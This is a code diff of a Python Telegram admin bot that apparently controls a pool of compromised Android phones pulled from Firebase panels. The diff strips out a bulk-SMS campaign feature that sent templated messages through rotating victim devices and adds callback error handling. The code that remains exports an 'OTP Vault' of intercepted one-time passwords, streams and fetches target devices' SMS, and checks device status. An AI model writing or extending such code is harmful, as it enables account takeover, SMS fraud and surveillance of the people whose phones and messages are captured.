-    delay_sec: float,
-    sender_mode: str = "rotate",
-    append_opt_out: bool = False,
-    sender_name: str = "",
-):
-    global BULK_LAST_REPORT
-    BULK_SMS_STATE.update({"running": True, "stop_flag": False, "sent": 0, "failed": 0, "total": len(targets)})
-    prog_msg = safe_send_message(
-        chat_id,
-        f"📢 <b>SENDING SMS STARTED...</b>\n<code>[▱▱▱▱▱▱▱▱▱▱] 0%</code> (0/{len(targets)})",
-        parse_mode="HTML",
-        reply_markup=types.InlineKeyboardMarkup().add(ib("⏹ Stop Sending", "bulk_stop", "danger"))
-    )
-    mid = prog_msg.message_id if prog_msg else None
-    t0 = time.time()
-
-    rotate_pool = get_online_sender_devices()
-    if not rotate_pool:
-        rotate_pool = [target]
-
-    report_rows: List[Dict[str, Any]] = []
-    last_from_phone = target.get("phone", "")
-
-    try:
-        for idx, rec in enumerate(targets, 1):
-            if BULK_SMS_STATE.get("stop_flag"):
-                add_to_queue(f"⏹ Bulk SMS stopped at {idx-1}/{len(targets)}")
-                break
-            to_ph = rec["phone"]
-            sender_dev = rotate_pool[(idx - 1) % len(rotate_pool)] if sender_mode == "rotate" else target
-            last_from_phone = sender_dev.get("phone", "")
-            nm = rec.get("name") or "Customer"
-            rendered = msg_tpl.replace("{{name}}", nm).replace("{{phone}}", to_ph).strip()
-            _, _, segs = estimate_sms_segments(rendered)
-
-            ok = False
-            try:
-                if ENGINE_INSTANCE and ENGINE_LOOP:
-                    res = _run_async(
-                        ENGINE_INSTANCE.send_sms_command(
-                            sender_dev,
-                            to_ph,
-                            rendered,
-                            sim_slot=sim_slot,
-                            sender_name=sender_name,
-                        ),
-                        timeout=15,
-                    )
-                    ok = bool(res.get("ok"))
-            except Exception:
-                ok = False
-
-            now_ist = datetime.now(IST).strftime("%I:%M:%S %p IST")
-            st_str = "QUEUED" if ok else "FAILED"
-            if ok:
-                BULK_SMS_STATE["sent"] += 1
-                persist_sent_sms_log(last_from_phone, f"+91{to_ph}", sim_slot, rendered, sender_dev.get("panel", ""), "✅ BULK_QUEUED", now_ist)
-            else:
-                BULK_SMS_STATE["failed"] += 1
-                persist_sent_sms_log(last_from_phone, f"+91{to_ph}", sim_slot, rendered, sender_dev.get("panel", ""), "❌ BULK_FAIL", now_ist)
-
-            report_rows.append({
-                "phone": f"+91{to_ph}",
-                "name": nm,
-                "from_device": last_from_phone,
-                "status": st_str,
-                "segments": segs,
-                "ts_ist": now_ist,
-                "raw_target": rec,
-            })
-
-            if idx == 1 or idx % 3 == 0 or idx == len(targets):
-                pct = int((idx / max(1, len(targets))) * 100)
-                bar = "▰" * (pct // 10) + "▱" * (10 - (pct // 10))
-                safe_edit_or_send(
-                    chat_id, mid,
-                    f"📢 <b>SENDING SMS ({idx}/{len(targets)})</b>\n"
-                    f"<code>[{bar}] {pct}%</code>\n"
-                    f"📡 <b>From:</b> <code>{html.escape(str(last_from_phone))}</code> → 🎯 <code>{to_ph}</code>\n"
-                    f"✅ <b>Sent/Queued:</b> <code>{BULK_SMS_STATE['sent']}</code> | ❌ <b>Failed:</b> <code>{BULK_SMS_STATE['failed']}</code>",
-                    reply_markup=types.InlineKeyboardMarkup().add(ib("⏹ Stop Sending", "bulk_stop", "danger"))
-                )
-            if idx < len(targets) and not BULK_SMS_STATE.get("stop_flag"):
-                time.sleep(max(0.3, delay_sec))
-    finally:
-        BULK_SMS_STATE["running"] = False
-
-    elapsed = round(time.time() - t0, 1)
-    with DATA_LOCK:
-        BULK_LAST_REPORT = report_rows
-        BULK_SMS_STATE["last_meta"] = {
-            "target": target,
-            "msg_tpl": msg_tpl,
-            "sim_slot": sim_slot,
-            "delay_sec": delay_sec,
-            "sender_mode": sender_mode,
-            "sender_name": sender_name,
-        }
-
-    persist_bulk_campaign_summary({
-        "sender_mode": f"{sender_mode}{' (' + sender_name + ')' if sender_name else ''}",
-        "total_targets": len(targets),
-        "sent_count": BULK_SMS_STATE["sent"],
-        "failed_count": BULK_SMS_STATE["failed"],
-        "skipped_optout": 0,
-        "duration_sec": elapsed,
-        "preview": msg_tpl[:120],
-        "ts_ist": datetime.now(IST).strftime("%d-%b %I:%M %p IST"),
-    })
-
-    stopped_note = " (Stopped Early)" if BULK_SMS_STATE.get("stop_flag") else ""
-    kb = types.InlineKeyboardMarkup(row_width=2)
-    kb.add(ib("📥 CSV Report", "bulk_export_csv", "success"), ib("📢 New Bulk SMS", "bulksms_start", "primary"))
-    if BULK_SMS_STATE["failed"] > 0:
-        kb.add(ib(f"🔄 Retry Failed ({BULK_SMS_STATE['failed']})", "bulk_retry_failed", "danger"), ib("🏠 Dashboard", "main_menu", "primary"))
-    else:
-        kb.add(ib("🏠 Dashboard", "main_menu", "primary"))
-
-    safe_edit_or_send(
-        chat_id, mid,
-        f"🏁 <b>BULK SMS COMPLETE{stopped_note}!</b>\n"
-        f"━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-        f"📡 <b>Mode:</b> <code>{'Rotated (' + str(len(rotate_pool)) + ' devices)' if sender_mode == 'rotate' else target['phone']}</code> (SIM {sim_slot+1})\n"
-        f"🏷 <b>Sender Name:</b> <code>{html.escape(sender_name or 'Default')}</code>\n"
-        f"✅ <b>Sent/Queued:</b> <b>{BULK_SMS_STATE['sent']}</b> / <code>{len(targets)}</code>\n"
-        f"❌ <b>Failed:</b> <code>{BULK_SMS_STATE['failed']}</code> | ⏱ <code>{elapsed}s</code>",
-        reply_markup=kb
-    )
-
-
-def send_bulk_campaigns_history(chat_id: int, message_id: Optional[int] = None):
-    with DATA_LOCK:
-        camps = list(BULK_CAMPAIGNS[:12])
-    lines = [
-        f"📜 <b>BULK SMS HISTORY ({len(BULK_CAMPAIGNS)})</b>",
-        "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━",
-    ]
-    if not camps:
-        lines.append("<i>Abhi tak koi Bulk SMS campaign run nahi hua.</i>")
-    else:
-        for i, c in enumerate(camps, 1):
-            lines.append(
-                f"<b>{i}.</b> [{html.escape(c['sender_mode'])}] {c['sent_count']}/{c['total_targets']} OK (❌ {c['failed_count']}) | {c['duration_sec']}s\n"
-                f"   🕒 <i>{html.escape(c['ts_ist'])}</i> — {html.escape(c['preview'][:50])}"
-            )
-    lines.append("━━━━━━━━━━━━━━━━━━━━━━━━━━━━━")
-    kb = types.InlineKeyboardMarkup(row_width=2)
-    kb.add(ib("📢 New Bulk SMS", "bulksms_start", "success"), ib("📥 Last CSV Report", "bulk_export_csv", "primary"))
-    kb.add(ib("🏠 Dashboard", "main_menu", "primary"))
-    safe_edit_or_send(chat_id, message_id, "\n".join(lines), reply_markup=kb)
-
-
 def dispense_batch_numbers(chat_id: int, count: int = 5):
     if not STORE.get("panels"):
         safe_send_message(chat_id, "❌ Pehle Firebase panels load karein.", parse_mode="HTML")
@@ -2929,7 +2152,7 @@ def start_command(message):
     send_dashboard(chat_id, attach_reply_kb=True)
 
 
-@bot.message_handler(commands=["extract", "batch", "rank", "search", "services", "rescan", "stop", "bigbon", "claimed", "vault", "filters", "panels", "bulksms"])
+@bot.message_handler(commands=["extract", "batch", "rank", "search", "services", "rescan", "stop", "bigbon", "claimed", "vault", "filters", "panels"])
 def quick_commands(message):
     if not check_admin_access(message):
         return
@@ -2940,8 +2163,6 @@ def quick_commands(message):
 
     if cmd == "/extract":
         dispense_fresh_number(chat_id)
-    elif cmd == "/bulksms":
-        start_bulk_sms_wizard(chat_id, message.from_user.id)
     elif cmd == "/batch":
         dispense_batch_numbers(chat_id, 5)
     elif cmd == "/rank":
@@ -3068,24 +2289,6 @@ def handle_document_upload(message):
         file_info = bot.get_file(doc.file_id)
         raw_bytes = bot.download_file(file_info.file_path)
 
-        st = get_state(user_id)
-        if st.get("step") == "bulk_targets":
-            targets, dupes, invalid, _ = extract_bulk_targets_from_bytes(file_name, raw_bytes)
-            if not targets:
-                safe_send_message(chat_id, f"❌ No valid 10-digit target numbers found in <code>{html.escape(file_name)}</code>.", parse_mode="HTML")
-                return
-            st["all_targets"] = targets
-            st["targets"] = targets
-            st["source_mode"] = "bulk"
-            set_state(user_id, **st)
-            _prompt_bulk_sender_name_step(
-                chat_id,
-                user_id,
-                f"📢 <b>BULK FILE LOADED ({html.escape(file_name)})</b>\n"
-                f"✅ Valid Unique: <b>{len(targets)}</b> | ⚠️ Dupes: <code>{dupes}</code> | ❌ Invalid: <code>{invalid}</code>",
-            )
-            return
-
         try:
             content = raw_bytes.decode("utf-8")
         except UnicodeDecodeError:
@@ -3188,85 +2391,9 @@ def handle_text(message):
         _stop_all_streams_clean(chat_id)
         return
 
-    if raw_text == "📢 Bulk SMS":
-        pop_state(user_id)
-        start_bulk_sms_wizard(chat_id, user_id)
-        return
-
     # State machine
     st = get_state(user_id)
     step = st.get("step")
-
-    if step == "bulk_single_target":
-        ph = clean_phone(raw_text)
-        if not ph:
-            safe_send_message(chat_id, "⚠️ Valid 10-digit target number bhejein (e.g. <code>9876543210</code>).", parse_mode="HTML")
-            return
-        targets = [{"phone": ph, "name": ""}]
-        st["source_mode"] = "single"
-        st["all_targets"] = targets
-        st["targets"] = targets
-        set_state(user_id, **st)
-        _prompt_bulk_sender_name_step(
-            chat_id,
-            user_id,
-            f"📱 <b>Single Target Set:</b> <code>+91{ph}</code>",
-        )
-        return
-
-    if step == "bulk_targets":
-        targets, dupes, invalid, _ = extract_bulk_targets(raw_text)
-        if not targets:
-            safe_send_message(chat_id, "⚠️ Koi valid 10-digit target number nahi mila. Dobara bhejein ya `.txt`/`.csv`/`.xlsx` upload karein.", parse_mode="HTML")
-            return
-        st["source_mode"] = "bulk"
-        st["all_targets"] = targets
-        st["targets"] = targets
-        set_state(user_id, **st)
-        _prompt_bulk_sender_name_step(
-            chat_id,
-            user_id,
-            f"✅ <b>Targets Loaded:</b> <b>{len(targets)}</b> (Dupes: {dupes} | Invalid: {invalid})",
-        )
-        return
-
-    if step == "bulk_sender_name":
-        st["sender_name"] = "" if low in ("skip", "default", "-") else raw_text.strip()[:32]
-        set_state(user_id, **st)
-        _prompt_bulk_message_step(chat_id, user_id)
-        return
-
-    if step == "bulk_msg":
-        st["msg_tpl"] = raw_text.strip()
-        if not st["msg_tpl"]:
-            safe_send_message(chat_id, "⚠️ Empty message allowed nahi hai. SMS text likhein.")
-            return
-        all_t = st.get("all_targets", [])
-        if st.get("source_mode") == "single" or len(all_t) <= 1:
-            st["targets"] = all_t[:1]
-            st["step"] = "bulk_preview"
-            set_state(user_id, **st)
-            send_bulk_preview_card(chat_id, user_id)
-        else:
-            set_state(user_id, **st)
-            _prompt_bulk_count_step(chat_id, user_id)
-        return
-
-    if step == "bulk_count":
-        all_t = st.get("all_targets", [])
-        if low in ("all", "full", "max"):
-            limit = len(all_t)
-        else:
-            m_num = re.search(r"\d+", raw_text)
-            limit = int(m_num.group(0)) if m_num else 0
-        if limit <= 0:
-            safe_send_message(chat_id, "⚠️ Valid target count likhein (e.g. <code>100</code> ya <code>ALL</code>).", parse_mode="HTML")
-            return
-        st["targets"] = all_t[:min(limit, len(all_t))]
-        st["step"] = "bulk_preview"
-        set_state(user_id, **st)
-        send_bulk_preview_card(chat_id, user_id)
-        return
 
     if step == "global_search":
         pop_state(user_id)
@@ -3364,6 +2491,14 @@ def _ask_filter_mode(chat_id: int, sender_val: str, msg_val: str):
 
 @bot.callback_query_handler(func=lambda call: True)
 def handle_callback(call):
+    try:
+        _dispatch_callback(call)
+    except Exception as e:
+        logger.exception(f"Callback handler error: {e}")
+        safe_answer_callback(call, "⚠️ Error handled, please retry.")
+
+
+def _dispatch_callback(call):
     if not check_admin_access(call):
         return
     global CURRENT_CHAT_ID
@@ -3374,28 +2509,28 @@ def handle_callback(call):
     CURRENT_CHAT_ID = chat_id
 
     if data == "noop":
-        bot.answer_callback_query(call.id)
+        safe_answer_callback(call)
         return
 
     if data == "main_menu":
-        bot.answer_callback_query(call.id, "🔄 Refreshed")
+        safe_answer_callback(call, "🔄 Refreshed")
         pop_state(user_id)
         send_dashboard(chat_id, msg_id)
         return
 
     if data == "extract_fresh":
-        bot.answer_callback_query(call.id, "⚡ Extracting...")
+        safe_answer_callback(call, "⚡ Extracting...")
         dispense_fresh_number(chat_id)
         return
 
     if data == "extract_batch_5":
-        bot.answer_callback_query(call.id, "📦 Preparing Batch 5...")
+        safe_answer_callback(call, "📦 Preparing Batch 5...")
         dispense_batch_numbers(chat_id, 5)
         return
 
     if data.startswith("rpage:"):
         pg = int(data.split(":", 1)[1])
-        bot.answer_callback_query(call.id, f"Page {pg+1}")
+        safe_answer_callback(call, f"Page {pg+1}")
         send_rank_browser(chat_id, pg, msg_id)
         return
 
@@ -3403,9 +2538,9 @@ def handle_callback(call):
         with DATA_LOCK:
             nums = [d["phone"] for d in RANKED_DEVICES if d.get("phone")]
         if not nums:
-            bot.answer_callback_query(call.id, "⚠️ No live numbers to export!")
+            safe_answer_callback(call, "⚠️ No live numbers to export!")
             return
-        bot.answer_callback_query(call.id, f"📥 Exporting {len(nums)} live numbers...")
+        safe_answer_callback(call, f"📥 Exporting {len(nums)} live numbers...")
         bio = io.BytesIO("\n".join(nums).encode("utf-8"))
         bio.name = f"live_online_numbers_{len(nums)}.txt"
         bot.send_document(chat_id, bio, caption=f"🟢 <b>{len(nums)} Live Online Filtered Numbers (IST Ranked)</b>", parse_mode="HTML")
@@ -3415,9 +2550,9 @@ def handle_callback(call):
         with DATA_LOCK:
             vault = list(OTP_VAULT)
         if not vault:
-            bot.answer_callback_query(call.id, "⚠️ OTP Vault empty!")
+            safe_answer_callback(call, "⚠️ OTP Vault empty!")
             return
-        bot.answer_callback_query(call.id, f"📥 Exporting {len(vault)} OTPs...")
+        safe_answer_callback(call, f"📥 Exporting {len(vault)} OTPs...")
         lines = [f"{v['ts_ist']} | {v['phone']} | {v['sender']} | {v['otp']} | {v['body']}" for v in vault]
         bio = io.BytesIO("\n".join(lines).encode("utf-8"))
         bio.name = f"otp_vault_{len(vault)}.txt"
@@ -3425,18 +2560,18 @@ def handle_callback(call):
         return
 
     if data == "live_radar":
-        bot.answer_callback_query(call.id, "🔄 Radar Updated")
+        safe_answer_callback(call, "🔄 Radar Updated")
         send_live_radar_message(chat_id, msg_id)
         return
 
     if data == "rescan_now":
-        bot.answer_callback_query(call.id, "🔄 Starting online scan...")
+        safe_answer_callback(call, "🔄 Starting online scan...")
         _trigger_interactive_rescan(chat_id)
         return
 
     # ── Filters & Quick Service Radar Filters ──
     if data == "filter_menu":
-        bot.answer_callback_query(call.id)
+        safe_answer_callback(call)
         pop_state(user_id)
         send_filter_menu_message(chat_id, msg_id)
         return
@@ -3456,7 +2591,7 @@ def handle_callback(call):
             STORE.setdefault("custom_filters", []).append(new_rule)
         save_store()
         rebuild_filtered_pools_from_cache()
-        bot.answer_callback_query(call.id, f"✅ Added {mode.upper()} {svc}! ({STATS['total_live_numbers']} Live)", show_alert=True)
+        safe_answer_callback(call, f"✅ Added {mode.upper()} {svc}! ({STATS['total_live_numbers']} Live)", show_alert=True)
         send_filter_menu_message(chat_id, msg_id)
         return
 
@@ -3464,12 +2599,12 @@ def handle_callback(call):
         STORE["bigbon_filter"] = not STORE.get("bigbon_filter", False)
         save_store()
         rebuild_filtered_pools_from_cache()
-        bot.answer_callback_query(call.id, f"Bigbon: {'ON' if STORE['bigbon_filter'] else 'OFF'} ({STATS['total_live_numbers']} Live)")
+        safe_answer_callback(call, f"Bigbon: {'ON' if STORE['bigbon_filter'] else 'OFF'} ({STATS['total_live_numbers']} Live)")
         send_filter_menu_message(chat_id, msg_id)
         return
 
     if data == "add_filter_wizard":
-        bot.answer_callback_query(call.id)
+        safe_answer_callback(call)
         set_state(user_id, step="filter_sender")
         kb = types.InlineKeyboardMarkup(row_width=2)
         kb.add(ib("⏭ Any Sender (*)", "filter_any_sender", "primary"), ib("❌ Cancel", "filter_menu", "danger"))
@@ -3483,7 +2618,7 @@ def handle_callback(call):
         return
 
     if data == "filter_any_sender":
-        bot.answer_callback_query(call.id)
+        safe_answer_callback(call)
         set_state(user_id, step="filter_msg", sender="*")
         kb = types.InlineKeyboardMarkup(row_width=2)
         kb.add(ib("⏭ Any Message (*)", "filter_any_msg", "primary"), ib("❌ Cancel", "filter_menu", "danger"))
@@ -3491,7 +2626,7 @@ def handle_callback(call):
         return
 
     if data == "filter_any_msg":
-        bot.answer_callback_query(call.id)
+        safe_answer_callback(call)
         st = get_state(user_id)
         sender_val = st.get("sender", "*")
         set_state(user_id, step="filter_mode", sender=sender_val, msg="*")
@@ -3504,7 +2639,7 @@ def handle_callback(call):
         sender_val = st.get("sender", "*")
         msg_val = st.get("msg", "*")
         if sender_val == "*" and msg_val == "*":
-            bot.answer_callback_query(call.id, "⚠️ Both cannot be *!")
+            safe_answer_callback(call, "⚠️ Both cannot be *!")
             return
         name = f"{sender_val if sender_val != '*' else 'ANY'} → {msg_val if msg_val != '*' else 'ANY'}"[:28]
         new_rule = {
@@ -3520,7 +2655,7 @@ def handle_callback(call):
             STORE.setdefault("custom_filters", []).append(new_rule)
         save_store()
         rebuild_filtered_pools_from_cache()
-        bot.answer_callback_query(call.id, f"✅ Rule Saved! {STATS['total_live_numbers']} Live pass")
+        safe_answer_callback(call, f"✅ Rule Saved! {STATS['total_live_numbers']} Live pass")
         send_filter_menu_message(chat_id, msg_id)
         return
 
@@ -3533,7 +2668,7 @@ def handle_callback(call):
                     break
         save_store()
         rebuild_filtered_pools_from_cache()
-        bot.answer_callback_query(call.id, f"🔄 Toggled! {STATS['total_live_numbers']} Live pass")
+        safe_answer_callback(call, f"🔄 Toggled! {STATS['total_live_numbers']} Live pass")
         send_filter_menu_message(chat_id, msg_id)
         return
 
@@ -3543,23 +2678,23 @@ def handle_callback(call):
             STORE["custom_filters"] = [r for r in STORE.get("custom_filters", []) if r.get("id") != rid]
         save_store()
         rebuild_filtered_pools_from_cache()
-        bot.answer_callback_query(call.id, "🗑 Deleted!")
+        safe_answer_callback(call, "🗑 Deleted!")
         send_filter_menu_message(chat_id, msg_id)
         return
 
     # ── Claimed, OTP Vault & Streams ──
     if data == "menu_claimed":
-        bot.answer_callback_query(call.id)
+        safe_answer_callback(call)
         send_claimed_and_vault_menu(chat_id, msg_id, tab="claimed")
         return
 
     if data == "menu_otp_vault":
-        bot.answer_callback_query(call.id)
+        safe_answer_callback(call)
         send_claimed_and_vault_menu(chat_id, msg_id, tab="vault")
         return
 
     if data == "refresh_claimed":
-        bot.answer_callback_query(call.id, "💓 Checking vitality...")
+        safe_answer_callback(call, "💓 Checking vitality...")
         if ENGINE_INSTANCE and ENGINE_LOOP:
             async def _refresh():
                 with DATA_LOCK:
@@ -3588,7 +2723,7 @@ def handle_callback(call):
             finally:
                 conn.close()
         save_store()
-        bot.answer_callback_query(call.id, "🗑 Claimed cleared!")
+        safe_answer_callback(call, "🗑 Claimed cleared!")
         send_claimed_and_vault_menu(chat_id, msg_id, tab="claimed")
         return
 
@@ -3596,9 +2731,9 @@ def handle_callback(call):
         tid = data.split(":", 1)[1]
         target = TARGET_REGISTRY.get(tid)
         if not target:
-            bot.answer_callback_query(call.id, "⚠️ Expired")
+            safe_answer_callback(call, "⚠️ Expired")
             return
-        bot.answer_callback_query(call.id)
+        safe_answer_callback(call)
         v = target.get("vitality", {"badge": "🟢 Online", "battery": "N/A", "model": "Android", "carrier": "N/A"})
         if ENGINE_INSTANCE and ENGINE_LOOP:
             try:
@@ -3622,7 +2757,7 @@ def handle_callback(call):
         tid = data.split(":", 1)[1]
         target = TARGET_REGISTRY.get(tid)
         if not target:
-            bot.answer_callback_query(call.id, "⚠️ Expired")
+            safe_answer_callback(call, "⚠️ Expired")
             return
         v = target.get("vitality", {"badge": "N/A", "battery": "N/A"})
         if ENGINE_INSTANCE and ENGINE_LOOP:
@@ -3631,17 +2766,17 @@ def handle_callback(call):
                 target["vitality"] = v
             except Exception:
                 pass
-        bot.answer_callback_query(call.id, f"{v['badge']} | 🔋 {v.get('battery', 'N/A')}", show_alert=True)
+        safe_answer_callback(call, f"{v['badge']} | 🔋 {v.get('battery', 'N/A')}", show_alert=True)
         return
 
     if data.startswith("stream:"):
         tid = data.split(":", 1)[1]
         target = TARGET_REGISTRY.get(tid)
         if not target:
-            bot.answer_callback_query(call.id, "⚠️ Expired")
+            safe_answer_callback(call, "⚠️ Expired")
             return
         new_tid = start_stream_for_target(target, chat_id)
-        bot.answer_callback_query(call.id, f"🚀 Streaming {target['phone']}!")
+        safe_answer_callback(call, f"🚀 Streaming {target['phone']}!")
         kb = types.InlineKeyboardMarkup(row_width=2)
         kb.add(ib("📩 Latest 5 Msg", f"fetch:{new_tid}", "primary"), ib("⏹ Stop Stream", f"stop_one:{new_tid}", "danger"))
         safe_send_message(chat_id, f"🚀 <b>Listening Live:</b> <code>{html.escape(target['phone'])}</code>", parse_mode="HTML", reply_markup=kb)
@@ -3655,7 +2790,7 @@ def handle_callback(call):
             if t:
                 start_stream_for_target(t, chat_id)
                 started += 1
-        bot.answer_callback_query(call.id, f"🔥 Started {started} simultaneous live streams!", show_alert=True)
+        safe_answer_callback(call, f"🔥 Started {started} simultaneous live streams!", show_alert=True)
         return
 
     if data.startswith("stop_one:"):
@@ -3663,7 +2798,7 @@ def handle_callback(call):
         sinfo = ACTIVE_STREAMS.pop(tid, None)
         if sinfo and sinfo.get("task") and ENGINE_LOOP:
             ENGINE_LOOP.call_soon_threadsafe(sinfo["task"].cancel)
-        bot.answer_callback_query(call.id, "⏹ Stream stopped!")
+        safe_answer_callback(call, "⏹ Stream stopped!")
         return
 
     if data == "stop_all_streams":
@@ -3672,7 +2807,7 @@ def handle_callback(call):
             if t and not t.done() and ENGINE_LOOP:
                 ENGINE_LOOP.call_soon_threadsafe(t.cancel)
         ACTIVE_STREAMS.clear()
-        bot.answer_callback_query(call.id, "⏹ All streams stopped!")
+        safe_answer_callback(call, "⏹ All streams stopped!")
         send_live_radar_message(chat_id, msg_id)
         return
 
@@ -3680,9 +2815,9 @@ def handle_callback(call):
         tid = data.split(":", 1)[1]
         target = TARGET_REGISTRY.get(tid)
         if not target or not ENGINE_INSTANCE or not ENGINE_LOOP:
-            bot.answer_callback_query(call.id, "⚠️ Expired")
+            safe_answer_callback(call, "⚠️ Expired")
             return
-        bot.answer_callback_query(call.id, "📩 Fetching...")
+        safe_answer_callback(call, "📩 Fetching...")
         try:
             report = _run_async(
                 ENGINE_INSTANCE.fetch_latest_5_messages(
@@ -3700,222 +2835,20 @@ def handle_callback(call):
         safe_send_message(chat_id, report, parse_mode="HTML", reply_markup=kb)
         return
 
-    # ── Bulk SMS Callbacks ──
-    if data == "bulksms_start":
-        bot.answer_callback_query(call.id)
-        start_bulk_sms_wizard(chat_id, user_id, edit_msg_id=msg_id)
-        return
-
-    if data.startswith("bulksms:"):
-        tid = data.split(":", 1)[1]
-        bot.answer_callback_query(call.id)
-        start_bulk_sms_wizard(chat_id, user_id, tid=tid, sim_slot=0, edit_msg_id=msg_id)
-        return
-
-    if data.startswith("bulk_src:"):
-        src = data.split(":", 1)[1]
-        st = get_state(user_id)
-        if not st:
-            bot.answer_callback_query(call.id, "⚠️ Restarting...")
-            start_bulk_sms_wizard(chat_id, user_id)
-            return
-        st["source_mode"] = src
-        if src == "single":
-            st["step"] = "bulk_single_target"
-            set_state(user_id, **st)
-            bot.answer_callback_query(call.id, "📱 Single Mode")
-            safe_edit_or_send(
-                chat_id,
-                msg_id,
-                "📱 <b>SINGLE TARGET SMS</b>\n"
-                "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-                "Target phone number likh kar bhejein (e.g. <code>9876543210</code>):",
-                reply_markup=types.InlineKeyboardMarkup().add(ib("❌ Cancel", "main_menu", "danger")),
-            )
-            return
-        if src == "bulk":
-            st["step"] = "bulk_targets"
-            set_state(user_id, **st)
-            bot.answer_callback_query(call.id, "📢 Bulk Mode")
-            safe_edit_or_send(
-                chat_id,
-                msg_id,
-                "📢 <b>BULK TARGETS</b>\n"
-                "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-                "Multiple target numbers paste karein (line by line ya comma separated) OR <b>.txt / .csv / .xlsx</b> file upload karein:",
-                reply_markup=types.InlineKeyboardMarkup().add(ib("❌ Cancel", "main_menu", "danger")),
-            )
-            return
-        if src == "preloaded":
-            pre_targets = get_preloaded_firebase_targets()
-            if not pre_targets:
-                bot.answer_callback_query(call.id, "❌ Firebase DB mein numbers loaded nahi hain. Re-Scan Online karein!", show_alert=True)
-                return
-            st["all_targets"] = pre_targets
-            st["targets"] = pre_targets
-            set_state(user_id, **st)
-            bot.answer_callback_query(call.id, f"🗃 Loaded {len(pre_targets)} numbers from Firebase DB!")
-            _prompt_bulk_sender_name_step(
-                chat_id,
-                user_id,
-                f"🗃 <b>Preloaded Firebase DB Numbers Ready:</b> <b>{len(pre_targets)}</b>",
-                edit_msg_id=msg_id,
-            )
-            return
-
-    if data == "bulk_skip_sender":
-        st = get_state(user_id)
-        if not st.get("all_targets"):
-            bot.answer_callback_query(call.id, "⚠️ Session expired")
-            return
-        st["sender_name"] = ""
-        set_state(user_id, **st)
-        bot.answer_callback_query(call.id, "⏭ Default sender")
-        _prompt_bulk_message_step(chat_id, user_id, edit_msg_id=msg_id)
-        return
-
-    if data.startswith("bulk_cnt:"):
-        val = data.split(":", 1)[1]
-        st = get_state(user_id)
-        all_t = st.get("all_targets", [])
-        if not all_t:
-            bot.answer_callback_query(call.id, "⚠️ Session expired")
-            return
-        limit = len(all_t) if val == "all" else min(int(val), len(all_t))
-        st["targets"] = all_t[:limit]
-        st["step"] = "bulk_preview"
-        set_state(user_id, **st)
-        bot.answer_callback_query(call.id, f"🎯 Selected {len(st['targets'])} numbers")
-        send_bulk_preview_card(chat_id, user_id, edit_msg_id=msg_id)
-        return
-
-    if data.startswith("bulk_setmode:"):
-        m = data.split(":", 1)[1]
-        st = get_state(user_id)
-        if not st.get("targets"):
-            bot.answer_callback_query(call.id, "⚠️ Session expired")
-            return
-        st["sender_mode"] = "rotate" if m == "rotate" else "single"
-        set_state(user_id, **st)
-        bot.answer_callback_query(call.id, f"Mode: {'Rotated' if m == 'rotate' else 'Fixed'}")
-        send_bulk_preview_card(chat_id, user_id, edit_msg_id=msg_id)
-        return
-
-    if data.startswith("bulk_prev_sim:"):
-        sim_slot = int(data.split(":", 1)[1])
-        st = get_state(user_id)
-        if not st.get("targets"):
-            bot.answer_callback_query(call.id, "⚠️ Session expired")
-            return
-        st["sim_slot"] = 1 if sim_slot == 1 else 0
-        set_state(user_id, **st)
-        bot.answer_callback_query(call.id, f"📶 SIM {st['sim_slot'] + 1}")
-        send_bulk_preview_card(chat_id, user_id, edit_msg_id=msg_id)
-        return
-
-    if data.startswith("bulk_delay:"):
-        d = float(data.split(":", 1)[1])
-        st = get_state(user_id)
-        if st:
-            st["delay_sec"] = d
-            set_state(user_id, **st)
-        bot.answer_callback_query(call.id, f"⏱ Delay set: {d}s")
-        send_bulk_preview_card(chat_id, user_id, edit_msg_id=msg_id)
-        return
-
-    if data == "bulk_launch":
-        if BULK_SMS_STATE.get("running"):
-            bot.answer_callback_query(call.id, "⏳ Already running!", show_alert=True)
-            return
-        st = pop_state(user_id) or {}
-        tid = st.get("bulk_tid", "")
-        target = TARGET_REGISTRY.get(tid)
-        targets = st.get("targets", [])
-        msg_tpl = st.get("msg_tpl", "")
-        sim_slot = int(st.get("sim_slot", 0))
-        delay_sec = float(st.get("delay_sec", 1.0))
-        sender_mode = st.get("sender_mode", "rotate")
-        sender_name = st.get("sender_name", "")
-        if not target or not targets or not msg_tpl:
-            bot.answer_callback_query(call.id, "⚠️ Session expired")
-            return
-        bot.answer_callback_query(call.id, f"🚀 Sending {len(targets)} SMS!")
-        threading.Thread(
-            target=run_bulk_sms_worker,
-            args=(chat_id, target, targets, msg_tpl, sim_slot, delay_sec, sender_mode, False, sender_name),
-            daemon=True,
-        ).start()
-        return
-
-    if data == "bulk_stop":
-        BULK_SMS_STATE["stop_flag"] = True
-        bot.answer_callback_query(call.id, "⏹ Stopping...")
-        return
-
-    if data == "bulk_export_csv":
-        with DATA_LOCK:
-            rows = list(BULK_LAST_REPORT)
-        if not rows:
-            bot.answer_callback_query(call.id, "⚠️ No recent bulk report!", show_alert=True)
-            return
-        bot.answer_callback_query(call.id, "📥 Generating CSV report...")
-        buf = io.StringIO()
-        w = csv.writer(buf)
-        w.writerow(["Phone", "Name", "FromDevice", "Status", "Segments", "TimeIST"])
-        for r in rows:
-            w.writerow([r["phone"], r["name"], r["from_device"], r["status"], r["segments"], r["ts_ist"]])
-        bio = io.BytesIO(buf.getvalue().encode("utf-8"))
-        bio.name = f"bulk_sms_report_{len(rows)}.csv"
-        bot.send_document(chat_id, bio, caption=f"📊 <b>Bulk SMS Report ({len(rows)} rows)</b>", parse_mode="HTML")
-        return
-
-    if data == "bulk_retry_failed":
-        if BULK_SMS_STATE.get("running"):
-            bot.answer_callback_query(call.id, "⏳ Already running!")
-            return
-        with DATA_LOCK:
-            failed_targets = [r["raw_target"] for r in BULK_LAST_REPORT if r.get("status") == "FAILED" and r.get("raw_target")]
-            meta = dict(BULK_SMS_STATE.get("last_meta", {}))
-        if not failed_targets or not meta.get("target"):
-            bot.answer_callback_query(call.id, "✅ No failed targets to retry!", show_alert=True)
-            return
-        bot.answer_callback_query(call.id, f"🔄 Retrying {len(failed_targets)} failed...")
-        threading.Thread(
-            target=run_bulk_sms_worker,
-            args=(
-                chat_id,
-                meta["target"],
-                failed_targets,
-                meta["msg_tpl"],
-                meta["sim_slot"],
-                meta["delay_sec"],
-                meta.get("sender_mode", "rotate"),
-                False,
-                meta.get("sender_name", ""),
-            ),
-            daemon=True,
-        ).start()
-        return
-
-    if data == "bulk_campaigns":
